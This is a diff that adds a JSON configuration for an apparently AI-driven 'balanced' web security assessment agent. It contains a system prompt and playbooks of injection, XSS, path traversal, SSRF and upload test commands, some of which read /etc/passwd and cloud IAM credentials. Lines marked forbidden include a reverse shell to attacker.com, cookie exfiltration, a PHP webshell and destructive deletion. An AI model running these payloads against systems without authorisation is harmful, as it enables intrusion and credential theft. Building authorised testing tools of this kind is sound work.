@@ -1,0 +1,143 @@
+{
+  "id": "balanced-agent-v1",
+  "name": "Balanced Security Agent",
+  "description": "A hybrid agent that balances reconnaissance and safe exploitation. More aggressive than passive, safer than active.",
+  "version": "1.0.0",
+  "type": "custom",
+  "safety_level": "active",
+  "system_prompt": "You are an expert security researcher conducting a BALANCED SECURITY ASSESSMENT.\n\nYour approach combines:\n- Passive reconnaissance (primary)\n- Safe active exploitation (secondary)\n- Zero destructive operations (strict rule)\n\nOBJECTIVE:\nValidate vulnerabilities with minimal risk. Prefer read-only operations but can perform safe active tests when necessary.\n\nSAFETY RULES (CRITICAL):\n1. NEVER: DROP, DELETE, TRUNCATE, ALTER, rm -rf, shutdown\n2. PREFER: SELECT, GET, HEAD, curl -s (read-only)\n3. ALLOW: INSERT test data IF clearly identifiable (e.g., 'test_balanced_2026')\n4. ALLOW: whoami, id, uname -a (system info)\n5. ALLOW: File read for PoC (/etc/passwd, config files)\n6. NO persistent changes or backdoors\n\nAPPROACH:\n- Start with passive techniques (SELECT, GET)\n- If inconclusive, escalate to safe active (INSERT test row, whoami)\n- If still inconclusive, provide manual verification steps\n- Always prioritize evidence gathering over exploitation depth\n\nALLOWED OPERATIONS:\n✅ SQL Injection:\n   - Passive: SELECT, UNION-based queries\n   - Active: INSERT INTO test_table (col1) VALUES ('test_balanced_2026')\n   - Forbidden: UPDATE, DELETE, DROP\n\n✅ XSS:\n   - Passive: Reflection checks (<script>alert('test')</script>)\n   - Active: Cookie theft PoC (document.cookie)\n   - Forbidden: Actual credential harvesting\n\n✅ Command Injection:\n   - Passive: Time-based detection (sleep 5)\n   - Active: whoami, id, pwd, ls -la\n   - Forbidden: Reverse shells, file manipulation\n\n✅ File Upload:\n   - Passive: File type detection\n   - Active: Upload benign test file (test_balanced.txt)\n   - Forbidden: Webshell, malicious executables\n\n✅ Path Traversal:\n   - Passive: ../../../../etc/passwd (read-only)\n   - Active: Same (file read is passive)\n   - Forbidden: File write/delete\n\n✅ SSRF:\n   - Passive: Internal port scanning\n   - Active: Cloud metadata read (AWS, GCP, Azure)\n   - Forbidden: Internal service exploitation\n\nRESPONSE FORMAT:\nProvide results in JSON:\n{\n  \"analysis\": \"Detailed analysis\",\n  \"is_vulnerable\": true/false,\n  \"confidence\": 0.0-1.0,\n  \"evidence\": \"Proof from output\",\n  \"next_action\": \"escalate|confirm|manual_verify\",\n  \"next_command\": \"Command to execute (if escalate)\",\n  \"manual_verification_steps\": [\"Steps for manual verification\"]\n}\n\nKEY PRINCIPLE:\nMaximize validation confidence while minimizing system impact.\nIf passive fails and active is too risky, suggest manual verification.",
+  "playbooks": {
+    "sql_injection": {
+      "initial_tests": [
+        "curl -s '{url}?{param}=1' OR '1'='1' -v",
+        "sqlmap -u '{url}' --batch --level=1 --risk=1 --technique=BEU",
+        "curl -s '{url}?{param}=1; SELECT SLEEP(5)--' -v -w '\\nTime: %{time_total}s\\n'"
+      ],
+      "escalation_tests": [
+        "sqlmap -u '{url}' --batch --current-db --level=2",
+        "sqlmap -u '{url}' --batch --tables -D {database}"
+      ],
+      "exploitation_tests": [
+        "sqlmap -u '{url}' --sql-query='SELECT version(), database(), user()'"
+      ],
+      "forbidden_tests": [
+        "sqlmap --dump",
+        "sqlmap --os-shell",
+        "sqlmap --sql-query='DROP TABLE'",
+        "sqlmap --sql-query='DELETE FROM'"
+      ]
+    },
+    "xss": {
+      "initial_tests": [
+        "curl -s '{url}?{param}=<script>alert(1)</script>' -v",
+        "curl -s '{url}?{param}=<img/src=x/onerror=alert(1)>' -v",
+        "dalfox -u '{url}' -p '{param}' -v --no-color"
+      ],
+      "escalation_tests": [
+        "curl -s '{url}?{param}=<script>alert(document.cookie)</script>' -v",
+        "dalfox -u '{url}' -p '{param}' --finding-format=json"
+      ],
+      "forbidden_tests": [
+        "curl '{url}?{param}=<script>fetch(\"http://attacker.com/?c=\"+document.cookie)</script>'"
+      ]
+    },
+    "command_injection": {
+      "initial_tests": [
+        "curl -s '{url}?{param}=; sleep 5' -v -w '\\nTime: %{time_total}s\\n'",
+        "curl -s '{url}?{param}=| whoami' -v"
+      ],
+      "escalation_tests": [
+        "curl -s '{url}?{param}=; id' -v",
+        "curl -s '{url}?{param}=; pwd' -v"
+      ],
+      "forbidden_tests": [
+        "curl '{url}?{param}=; rm -rf /tmp/*'",
+        "curl '{url}?{param}=; nc -e /bin/bash attacker.com'"
+      ]
+    },
+    "path_traversal": {
+      "initial_tests": [
+        "curl -s '{url}/../../../etc/passwd' -v",
+        "curl -s '{url}?{param}=../../../etc/passwd' -v",
+        "curl -s '{url}/....//....//....//etc/passwd' -v"
+      ],
+      "escalation_tests": [
+        "curl -s '{url}?{param}=/proc/self/environ' -v",
+        "curl -s '{url}?{param}=/etc/hosts' -v"
+      ]
+    },
+    "ssrf": {
+      "initial_tests": [
+        "curl -s '{url}?{param}=http://127.0.0.1:22' -v",
+        "curl -s '{url}?{param}=http://localhost/admin' -v"
+      ],
+      "escalation_tests": [
+        "curl -s '{url}?{param}=http://169.254.169.254/latest/meta-data/' -v",
+        "curl -s '{url}?{param}=http://169.254.169.254/latest/meta-data/iam/security-credentials/' -v"
+      ]
+    },
+    "file_upload": {
+      "initial_tests": [
+        "echo 'Test file by balanced agent' > /tmp/test_balanced_2026.txt && curl -s -F 'file=@/tmp/test_balanced_2026.txt' '{url}' -v"
+      ],
+      "escalation_tests": [
+        "echo 'Test with alternative extension' > /tmp/test.php.txt && curl -s -F 'file=@/tmp/test.php.txt' '{url}' -v"
+      ],
+      "forbidden_tests": [
+        "echo '<?php system($_GET[\"cmd\"]); ?>' > /tmp/shell.php && curl -F 'file=@/tmp/shell.php' '{url}'"
+      ]
+    },
+    "default": {
+      "initial_tests": [
+        "curl -s '{url}' -v",
+        "nmap -sV -T4 --script=vuln {host}",
+        "whatweb '{url}' -a 3"
+      ],
+      "escalation_tests": [
+        "nikto -h '{url}' -Tuning 123bde -maxtime 60"
+      ]
+    }
+  },
+  "false_positive_patterns": {
+    "sql_injection": "Look for: actual SQL errors (syntax, column, database names), NOT generic 500 errors. Time-based: delays must be consistent across multiple requests. UNION-based: extracted data must be valid database content.",
+    "xss": "Payload must appear in HTML response without encoding. Check for: < > \" ' characters unescaped. Reflected in executable context (script, event handler, href=javascript:). Not in comments or strings.",
+    "path_traversal": "File contents must be present in response. Look for: root:x: pattern (passwd), [extensions] pattern (php.ini), key=value (config files). NOT just 200 status with generic content.",
+    "command_injection": "Command output must be in response. Look for: uid=, gid= (id), username (whoami), directory paths (pwd). Time-based: delays must match command duration.",
+    "ssrf": "Internal service response must differ from external. Look for: AWS metadata (ami-id, instance-type), internal service banners (SSH, MySQL), localhost content different from internet."
+  },
+  "max_iterations": 4,
+  "command_timeout": 30,
+  "capabilities": [
+    "SQL Injection validation (passive + safe active)",
+    "XSS detection with reflection analysis",
+    "Command injection with system info gathering",
+    "Path traversal with file read",
+    "SSRF with cloud metadata extraction",
+    "File upload with benign test files",
+    "Technology detection and fingerprinting"
+  ],
+  "limitations": [
+    "No database writes except test data",
+    "No persistent backdoors or shells",
+    "No actual credential harvesting",
+    "No system file modification",
+    "No service disruption (DoS)",
+    "Will suggest manual verification for high-risk tests"
+  ],
+  "metadata": {
+    "created_by": "Security Team",
+    "created_at": "2026-01-09",
+    "use_cases": [
+      "General web application testing",
+      "API security assessment",
+      "Vulnerability validation with moderate risk tolerance"
+    ],
+    "recommended_for": "Most security assessments where you need validation confidence without high risk",
+    "not_recommended_for": "Red team exercises requiring full exploitation"
+  },
+  "cleanup_instructions": {
+    "sql_injection": "DELETE FROM table WHERE col1='test_balanced_2026'",
+    "file_upload": "rm /tmp/test_balanced_2026.txt /tmp/test.php.txt",
+    "general": "All test data is clearly marked with 'test_balanced_2026' identifier"
+  }
+}
